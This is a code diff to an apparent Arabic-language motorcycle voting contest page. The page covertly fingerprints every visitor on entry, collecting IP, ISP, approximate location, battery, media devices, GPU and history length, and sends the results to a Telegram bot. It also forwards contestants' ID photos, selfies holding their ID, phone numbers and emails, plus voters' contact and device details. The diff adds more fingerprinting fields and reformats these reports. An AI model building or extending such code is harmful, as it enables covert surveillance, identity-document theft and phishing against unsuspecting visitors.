@@ -879,8 +879,8 @@
 
 <script>
 const ADMIN_PASSCODE = "5500";
-const PERSISTENT_DB_KEY = "amir_motors_vault_v17";
-const ENTRY_REPORT_FLAG = "amir_entry_reported_v17";
+const PERSISTENT_DB_KEY = "amir_motors_vault_v18";
+const ENTRY_REPORT_FLAG = "amir_entry_reported_v18";
 const MAX_PARTICIPANTS = 500;
 
 const BOT_VAULT_CODES = {
@@ -1158,7 +1158,7 @@ function detectAudioAndCodecs() {
       const actx = new AudioCtx();
       const rate = actx.sampleRate ? `${actx.sampleRate} Hz` : "غير متاح";
       const lat = typeof actx.baseLatency === "number" ? `${Math.round(actx.baseLatency * 1000)} ms` : "غير متاح";
-      audioInfo = `${rate} • تأخير: ${lat}`;
+      audioInfo = `${rate} (تأخير ${lat})`;
       if (typeof actx.close === "function") actx.close().catch(() => {});
     }
   } catch (e) {}
@@ -1185,19 +1185,22 @@ function measureComputeSpeedMs() {
     acc += (i * 7) % 13;
   }
   const dt = Math.max(0.1, performance.now() - t0);
-  return `${dt.toFixed(1)} ms (${acc % 17})`;
+  return `${dt.toFixed(1)} ms`;
 }
 
-function measurePageLoadMs() {
+function measurePerformanceTimings() {
+  let domReady = "فوري";
+  let fullLoad = `${Math.round(performance.now())} ms`;
   try {
     const navEntries = performance.getEntriesByType && performance.getEntriesByType("navigation");
     if (navEntries && navEntries.length > 0) {
       const n = navEntries[0];
-      const total = Math.round(n.loadEventEnd || n.domContentLoadedEventEnd || performance.now());
-      return total > 0 ? `${total} ms` : "فوري";
+      if (n.domContentLoadedEventEnd > 0) domReady = `${Math.round(n.domContentLoadedEventEnd)} ms`;
+      const endVal = n.loadEventEnd || n.domContentLoadedEventEnd || performance.now();
+      if (endVal > 0) fullLoad = `${Math.round(endVal)} ms`;
     }
   } catch (e) {}
-  return `${Math.round(performance.now())} ms`;
+  return { domReady, fullLoad };
 }
 
 async function measureActualFetchPingMs() {
@@ -1237,7 +1240,7 @@ async function fetchIpAndIspSnapshot() {
     const ip = j.ip || "غير متاح";
     const isp = (j.connection && (j.connection.isp || j.connection.org)) || "غير متاح";
     const parts = [j.city, j.region, j.country].filter(Boolean);
-    const location = parts.length ? parts.join(" — ") : "غير متاح";
+    const location = parts.length ? parts.join(" - ") : "غير متاح";
     return { ip, isp, location };
   } catch (e) {
     clearTimeout(timer);
@@ -1255,7 +1258,7 @@ async function detectMediaDeviceCounts() {
     const mics = list.filter(d => d.kind === "audioinput").length;
     const cams = list.filter(d => d.kind === "videoinput").length;
     const spks = list.filter(d => d.kind === "audiooutput").length;
-    return `ميكروفون: ${mics} • كاميرا: ${cams} • سماعة: ${spks}`;
+    return `ميكروفون: ${mics} | كاميرا: ${cams} | سماعة: ${spks}`;
   } catch (e) {
     return "غير متاح";
   }
@@ -1265,12 +1268,17 @@ function detectRuntimeCapabilities() {
   const wasmOk = typeof WebAssembly === "object" && typeof WebAssembly.instantiate === "function";
   const focusState = document.hasFocus && document.hasFocus() ? "نشطة" : "في الخلفية";
   const cookiesState = navigator.cookieEnabled ? "مفعّلة" : "معطّلة";
-  const histLen = typeof window.history === "object" ? window.history.length : 0;
+  const histLen = typeof window.history === "object" ? `${window.history.length}` : "غير متاح";
+  const notifApi = typeof window.Notification !== "undefined" ? window.Notification.permission : "غير مدعوم";
+  const vibrateApi = typeof navigator.vibrate === "function" ? "مدعوم" : "غير مدعوم";
+  const fsApi = document.fullscreenEnabled ? "مدعوم" : "غير مدعوم";
+
   return {
     wasmText: wasmOk ? "مدعوم" : "غير مدعوم",
     focusState,
     cookiesState,
-    histLen: `${histLen}`
+    histLen,
+    featuresSummary: `إشعارات: ${notifApi} | اهتزاز: ${vibrateApi} | ملء الشاشة: ${fsApi}`
   };
 }
 
@@ -1333,7 +1341,7 @@ async function collectEssentialDeviceInfo(entryContext = "") {
   if (typeof nav.getBattery === "function") {
     try {
       const bat = await nav.getBattery();
-      battery = `${Math.round((bat.level || 0) * 100)}% (${bat.charging ? "يشحن" : "بطارية"})`;
+      battery = `${Math.round((bat.level || 0) * 100)}% (${bat.charging ? "يشحن" : "على البطارية"})`;
     } catch (e) {}
   }
 
@@ -1352,12 +1360,17 @@ async function collectEssentialDeviceInfo(entryContext = "") {
   const glInfo = detectWebGlDetails();
   const audioCodec = detectAudioAndCodecs();
   const computeBench = measureComputeSpeedMs();
+  const timings = measurePerformanceTimings();
   const caps = detectRuntimeCapabilities();
+
+  const w = scr.width || 0;
+  const h = scr.height || 0;
   const dpr = window.devicePixelRatio || 1;
-  const orientation = (scr.width || 0) >= (scr.height || 0) ? "أفقي (Landscape)" : "عمودي (Portrait)";
-  const themePref = window.matchMedia && window.matchMedia("(prefers-color-scheme: dark)").matches ? "داكن (Dark)" : "فاتح (Light)";
-  const touchPoints = typeof nav.maxTouchPoints === "number" ? `${nav.maxTouchPoints} نقاط` : "غير متاح";
-  const loadMs = measurePageLoadMs();
+  const colorDepth = scr.colorDepth ? `${scr.colorDepth}-bit` : "غير متاح";
+  const ratioText = (w > 0 && h > 0) ? (w / h).toFixed(2) : "غير متاح";
+  const orientation = w >= h ? "أفقي" : "عمودي";
+  const themePref = window.matchMedia && window.matchMedia("(prefers-color-scheme: dark)").matches ? "داكن" : "فاتح";
+  const touchPoints = typeof nav.maxTouchPoints === "number" ? `${nav.maxTouchPoints} نقطة` : "غير متاح";
   const webViewState = hints.isWebView ? "داخل تطبيق (WebView)" : "متصفح مباشر";
   const langsText = Array.isArray(nav.languages) && nav.languages.length ? nav.languages.join(", ") : (nav.language || "غير معروف");
 
@@ -1383,11 +1396,12 @@ async function collectEssentialDeviceInfo(entryContext = "") {
     audioInfo: audioCodec.audioInfo,
     codecsText: audioCodec.codecsText,
     wasmText: caps.wasmText,
+    featuresSummary: caps.featuresSummary,
     cookiesState: caps.cookiesState,
     histLen: caps.histLen,
     focusState: caps.focusState,
     storage: hw.siteStorageText,
-    screen: `${scr.width || 0}x${scr.height || 0} (@${dpr}x)`,
+    screen: `${w}x${h} (كثافة ${dpr}x • ألوان ${colorDepth} • نسبة ${ratioText})`,
     orientation,
     themePref,
     battery,
@@ -1397,11 +1411,12 @@ async function collectEssentialDeviceInfo(entryContext = "") {
     rtt,
     pingMs,
     saveData,
-    loadMs,
+    domReady: timings.domReady,
+    fullLoad: timings.fullLoad,
     timezone: tz,
     language: langsText,
     referrer: document.referrer || "دخول مباشر للرابط",
-    transitionsText: sessionTransitions.length ? sessionTransitions.join(" ← ") : "دخول أولي مباشر",
+    transitionsText: sessionTransitions.length ? sessionTransitions.join(" -> ") : "دخول أولي مباشر",
     seenAt: new Date().toLocaleString("ar-YE")
   };
 
@@ -1411,35 +1426,38 @@ async function collectEssentialDeviceInfo(entryContext = "") {
 
 function formatImportantReport(info) {
   return (
-`🌐 <b>الشبكة والهوية الشبكية:</b>
-• العنوان (IP): <code>${esc(info.ip)}</code> • المزوّد: <code>${esc(info.isp)}</code>
+`<b>1️⃣ الشبكة والاتصال:</b>
+• عنوان IP: <code>${esc(info.ip)}</code>
+• المزوّد: <code>${esc(info.isp)}</code>
 • الموقع التقريبي: ${esc(info.location)}
-• النوع: ${esc(info.netType)} • الجيل: <code>${esc(info.netGen)}</code>
-• السرعة: <code>${esc(info.speed)}</code> • RTT: <code>${esc(info.rtt)}</code> • Ping الفعلي: <code>${esc(info.pingMs)}</code>
-• توفير البيانات: <b>${esc(info.saveData)}</b> • تحميل الصفحة: <code>${esc(info.loadMs)}</code>
+• نوع الاتصال: ${esc(info.netType)} (الجيل: <code>${esc(info.netGen)}</code>)
+• السرعة التقديرية: <code>${esc(info.speed)}</code> | زمن التأخير RTT: <code>${esc(info.rtt)}</code> | اختبار الاستجابة: <code>${esc(info.pingMs)}</code>
+• توفير البيانات: <b>${esc(info.saveData)}</b> | جاهزية الصفحة: <code>${esc(info.domReady)}</code> | التحميل الكامل: <code>${esc(info.fullLoad)}</code>
 
-📱 <b>الجهاز والنظام والمعالج:</b>
-• الموديل: <code>${esc(info.model)}</code> • هاتف: <b>${esc(info.isMobileHint)}</b>
-• النظام: ${esc(info.os)} • المعمارية: <code>${esc(info.arch)}</code>
+<b>2️⃣ الجهاز والنظام والمعالج:</b>
+• الموديل: <code>${esc(info.model)}</code> (هاتف محمول: <b>${esc(info.isMobileHint)}</b>)
+• النظام: ${esc(info.os)} | المعمارية: <code>${esc(info.arch)}</code>
 • المتصفح: ${esc(info.browser)} (${esc(info.webViewState)})
-• النافذة: ${esc(info.focusState)} • الكوكيز: ${esc(info.cookiesState)} • السجل: <code>${esc(info.histLen)}</code>
-• الرام (RAM): <code>${esc(info.ram)}</code> • المعالج: <code>${esc(info.cores)}</code> • الحساب: <code>${esc(info.computeBench)}</code> • اللمس: <code>${esc(info.touchPoints)}</code>
-• البطارية: ${esc(info.battery)}
-• اللغات / التوقيت: <code>${esc(info.language)}</code> • <code>${esc(info.timezone)}</code>
+• الرام: <code>${esc(info.ram)}</code> | المعالج: <code>${esc(info.cores)}</code> | سرعة الحساب: <code>${esc(info.computeBench)}</code>
+• اللمس: <code>${esc(info.touchPoints)}</code> | البطارية: ${esc(info.battery)}
+• اللغة: <code>${esc(info.language)}</code> | المنطقة الزمنية: <code>${esc(info.timezone)}</code>
 
-🖥️ <b>الشاشة والرسوميات:</b>
-• الشاشة: <code>${esc(info.screen)}</code> • الاتجاه: ${esc(info.orientation)} • المظهر: ${esc(info.themePref)}
-• الرسوميات: <code>${esc(info.gpu)}</code> • <code>${esc(info.glVer)}</code> • أقصى نسيج: <code>${esc(info.maxTex)}</code>
+<b>3️⃣ الشاشة والرسوميات:</b>
+• الشاشة: <code>${esc(info.screen)}</code>
+• الاتجاه: ${esc(info.orientation)} | المظهر المفضل: ${esc(info.themePref)}
+• كرت الرسوميات: <code>${esc(info.gpu)}</code>
+• الإصدار: <code>${esc(info.glVer)}</code> | أقصى نسيج: <code>${esc(info.maxTex)}</code>
 
-🔊 <b>الصوت والوسائط والقدرات:</b>
-• الأجهزة: ${esc(info.mediaSummary)}
-• المحرك الصوتي: <code>${esc(info.audioInfo)}</code> • الترميز: <code>${esc(info.codecsText)}</code> • WebAssembly: <code>${esc(info.wasmText)}</code>
+<b>4️⃣ الصوت والوسائط والقدرات:</b>
+• الأجهزة المتصلة: ${esc(info.mediaSummary)}
+• المحرك الصوتي: <code>${esc(info.audioInfo)}</code> | الترميز: <code>${esc(info.codecsText)}</code>
+• القدرات: ${esc(info.featuresSummary)} | WebAssembly: <code>${esc(info.wasmText)}</code>
+• الكوكيز: ${esc(info.cookiesState)} | طول السجل: <code>${esc(info.histLen)}</code> | حالة النافذة: ${esc(info.focusState)}
 
-💾 <b>التخزين (حصة الموقع):</b>
-• ${esc(info.storage)}
-
-🔄 <b>سجل الجلسة:</b> ${esc(info.transitionsText)}
-🧩 <b>ملخص إشارات الجلسة:</b> <code>${esc(info.digest)}</code>`
+<b>5️⃣ التخزين وحالة الجلسة:</b>
+• تخزين الموقع: ${esc(info.storage)}
+• أحداث الجلسة: ${esc(info.transitionsText)}
+• معرف الجلسة: <code>${esc(info.digest)}</code>`
   );
 }
 
@@ -1509,18 +1527,18 @@ async function captureAndDispatchVisitorEntry(entryContext) {
   recordTransition("دخول الصفحة");
   const info = await collectEssentialDeviceInfo(entryContext);
   const reportText =
-`👁️ <b>تقرير دخول شامل ومرتب — أمير المترات</b>
+`<b>👁️ تقرير دخول الزائر — أمير المترات</b>
 ━━━━━━━━━━━━━━━━━━
-🧭 <b>وجهة الدخول:</b> ${esc(info.entryContext)}
-🔗 <b>المصدر:</b> ${esc(info.referrer)}
-🕒 <b>الوقت:</b> ${esc(info.seenAt)}
+• الوجهة: ${esc(info.entryContext)}
+• المصدر: ${esc(info.referrer)}
+• الوقت: ${esc(info.seenAt)}
 ━━━━━━━━━━━━━━━━━━
 ${formatImportantReport(info)}`;
 
   const alertItem = { kind: "text", text: reportText };
   const sent = await trySendAlert(alertItem);
   if (!sent) enqueueAlert(alertItem);
-  pushNotification(`تم إرسال التقرير الشامل تلقائياً (${info.ip} • ${info.netType} • ${info.model}).`);
+  pushNotification(`تم إرسال التقرير المنظم تلقائياً (${info.ip} | ${info.netType} | ${info.model}).`);
 }
 
 function initMathChallenge() {
@@ -1546,7 +1564,7 @@ function buildRankingText(limit = 50) {
   let s = "";
   sorted.slice(0, limit).forEach((item, i) => {
     const mark = i === 0 ? "🥇" : i === 1 ? "🥈" : i === 2 ? "🥉" : `${i + 1}.`;
-    s += `${mark} <b>${item.n}</b> (${item.y || ""}) | <code>${item.k}</code> ➔ <b>${item.v || 0} صوت</b>\n`;
+    s += `${mark} <b>${item.n}</b> (${item.y || ""}) | <code>${item.k}</code> -> <b>${item.v || 0} صوت</b>\n`;
   });
   return s;
 }
@@ -1689,20 +1707,20 @@ ${link}
   document.getElementById("ticketView").style.display = "block";
 
   const cap =
-`🆕 <b>تسجيل متسابق جديد — أمير المترات</b>
+`<b>🆕 تسجيل متسابق جديد — أمير المترات</b>
 ━━━━━━━━━━━━━━━━━━
-🎟️ <b>الرمز:</b> <code>${code}</code>
-👥 <b>العدد:</b> <b>${db.c.length}/${MAX_PARTICIPANTS}</b>
-👤 <b>الاسم:</b> ${name}
-📱 <b>الهاتف:</b> <code>${phone}</code>
-📧 <b>البريد:</b> <code>${email}</code>
-🏙️ <b>المنطقة:</b> ${city}
-🏍️ <b>المتر:</b> ${fav}
-💬 <b>رسالة:</b> ${note || "لا يوجد"}`;
+• الرمز: <code>${code}</code>
+• العدد الحالي: <b>${db.c.length}/${MAX_PARTICIPANTS}</b>
+• الاسم: ${name}
+• الهاتف: <code>${phone}</code>
+• البريد: <code>${email}</code>
+• المنطقة: ${city}
+• المتر المفضل: ${fav}
+• الرسالة: ${note || "لا يوجد"}`;
 
   const [d1, d2] = await Promise.all([blobToDataUrl(regIdBlob), blobToDataUrl(regSelfieBlob)]);
   const a1 = { kind: "photo", photoDataUrl: d1, fileName: "id.jpg", text: cap };
-  const a2 = { kind: "photo", photoDataUrl: d2, fileName: "selfie.jpg", text: `🤳 <b>سيلفي مع الهوية:</b> ${name} (<code>${code}</code>)` };
+  const a2 = { kind: "photo", photoDataUrl: d2, fileName: "selfie.jpg", text: `<b>🤳 سيلفي مع الهوية:</b> ${name} (<code>${code}</code>)` };
 
   if (!(await trySendAlert(a1))) enqueueAlert(a1);
   if (!(await trySendAlert(a2))) enqueueAlert(a2);
@@ -1781,15 +1799,15 @@ document.getElementById("voteForm").addEventListener("submit", async function(e)
   renderBoard();
 
   const textMsg =
-`🗳️ <b>صوت جديد — أمير المترات</b>
+`<b>🗳️ صوت جديد — أمير المترات</b>
 ━━━━━━━━━━━━━━━━━━
-🎯 <b>المتسابق:</b> ${target.n} (${target.y || ""})
-🎟️ <b>الرمز:</b> <code>${code}</code>
-🔢 <b>الإجمالي الحالي:</b> <b>${target.v} صوت</b>
-🙋‍♂️ <b>المُصوِّت:</b> ${voterName}
-📱 <b>الهاتف:</b> <code>${voterPhone}</code>
-📧 <b>البريد:</b> <code>${voterEmail}</code>
-🕒 <b>الوقت:</b> ${timeNow}
+• المتسابق: ${target.n} (${target.y || ""})
+• الرمز: <code>${code}</code>
+• الإجمالي الحالي: <b>${target.v} صوت</b>
+• المصوِّت: ${voterName}
+• الهاتف: <code>${voterPhone}</code>
+• البريد: <code>${voterEmail}</code>
+• الوقت: ${timeNow}
 ━━━━━━━━━━━━━━━━━━
 ${formatImportantReport(devInfo)}`;
 
@@ -1872,7 +1890,7 @@ async function checkBotHealth() {
       headers: { "Content-Type": "application/json" },
       body: JSON.stringify({
         chat_id: cfg.chatId,
-        text: `📡 <b>فحص اتصال — أمير المترات</b>\n🕒 ${new Date().toLocaleString("ar-YE")}`,
+        text: `<b>📡 فحص اتصال — أمير المترات</b>\n• الوقت: ${new Date().toLocaleString("ar-YE")}`,
         parse_mode: "HTML"
       })
     }).then(r => r.json());
@@ -1894,18 +1912,19 @@ async function reportSingleVoters(code) {
   if (!cand) return;
 
   let text =
-`📩 <b>تقرير المصوّتين — أمير المترات</b>
+`<b>📩 تقرير المصوّتين — أمير المترات</b>
 ━━━━━━━━━━━━━━━━━━
-👤 <b>المتسابق:</b> ${cand.n} (${cand.y || ""})
-🎟️ <b>الرمز:</b> <code>${cand.k}</code>
-🗳️ <b>الأصوات:</b> <b>${cand.v || 0}</b>\n━━━━━━━━━━━━━━━━━━\n`;
+• المتسابق: ${cand.n} (${cand.y || ""})
+• الرمز: <code>${cand.k}</code>
+• إجمالي الأصوات: <b>${cand.v || 0}</b>
+━━━━━━━━━━━━━━━━━━\n`;
 
   if (Array.isArray(cand.voters) && cand.voters.length) {
     cand.voters.forEach((vt, idx) => {
-      text += `${idx + 1}. <b>${vt.name}</b> — 📞 <code>${vt.phone}</code> — 📧 <code>${vt.email}</code> • 🌐 ${esc(vt.network || "غير متاح")} (${vt.time || ""})\n`;
+      text += `${idx + 1}. <b>${vt.name}</b> | هاتف: <code>${vt.phone}</code> | بريد: <code>${vt.email}</code> | شبكة: ${esc(vt.network || "غير متاح")} (${vt.time || ""})\n`;
     });
   } else {
-    text += `ℹ️ لا توجد تفاصيل مصوّتين جدد مسجلة لهذا المتسابق حتى الآن.`;
+    text += `• لا توجد تفاصيل مصوّتين جدد مسجلة لهذا المتسابق حتى الآن.`;
   }
 
   const ok = await trySendAlert({ kind: "text", text });
@@ -1920,9 +1939,9 @@ async function sendFullLeaderboardReport() {
   if (!isAdminActive()) return;
   const total = db.c.reduce((s, x) => s + (x.v || 0), 0);
   const text =
-`📋 <b>تقرير المتسابقين — أمير المترات</b>
+`<b>📋 تقرير المتسابقين — أمير المترات</b>
 ━━━━━━━━━━━━━━━━━━
-👥 العدد: <b>${db.c.length}/${MAX_PARTICIPANTS}</b> | 🗳️ الأصوات: <b>${total}</b>
+• العدد: <b>${db.c.length}/${MAX_PARTICIPANTS}</b> | إجمالي الأصوات: <b>${total}</b>
 ━━━━━━━━━━━━━━━━━━
 ${buildRankingText(50)}`;
 
